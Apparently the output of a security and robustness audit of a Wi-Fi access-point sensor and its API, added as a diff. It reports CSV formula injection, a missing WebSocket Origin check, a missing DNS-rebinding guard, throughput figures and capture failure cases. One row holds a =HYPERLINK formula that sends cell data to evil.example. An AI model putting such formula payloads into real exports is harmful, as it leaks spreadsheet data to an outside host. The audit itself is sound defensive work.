@@ -1,0 +1,19 @@
+
+=== API: CSV formula injection and cross-site WebSocket
+  aps.csv row: 00:11:22:33:44:55,"=HYPERLINK(""http://evil.example/?""&A1,""x"")",6,30,17672256
+  decoded SSID cell starts with '=' (spreadsheet formula): True
+  WebSocket from Origin https://evil.example accepted (no Origin check)
+  GET with Host: attacker.example -> 200 (DNS-rebinding guard: none)
+
+=== throughput: parse + pipeline on synthetic beacons, and flush cost with many APs
+  process(): 2,477 beacons/s (one AP, prebuilt Scapy objects)
+  Scapy dissection alone: 1,990 frames/s
+  100 APs x 300 samples: evaluate 0.06 s, record 0.01 s (first) / 0.01 s (next); runs inside the capture callback
+  500 APs x 300 samples: evaluate 0.31 s, record 0.03 s (first) / 0.02 s (next); runs inside the capture callback
+
+=== capture: every channel fails to tune (adapter unplugged)
+  1 s run: 3414012 set_channel calls (each = one `iw` process live), 3414012 failed hops, packets=0; returned after 1.00 s; no error raised
+
+=== sensor: preflight fails (e.g. not root) -> what does the database say?
+  raised: monitor-mode capture must run as root
+  sensor_status mode=live observed_at set=True -> API reports 'online' for ~15 s
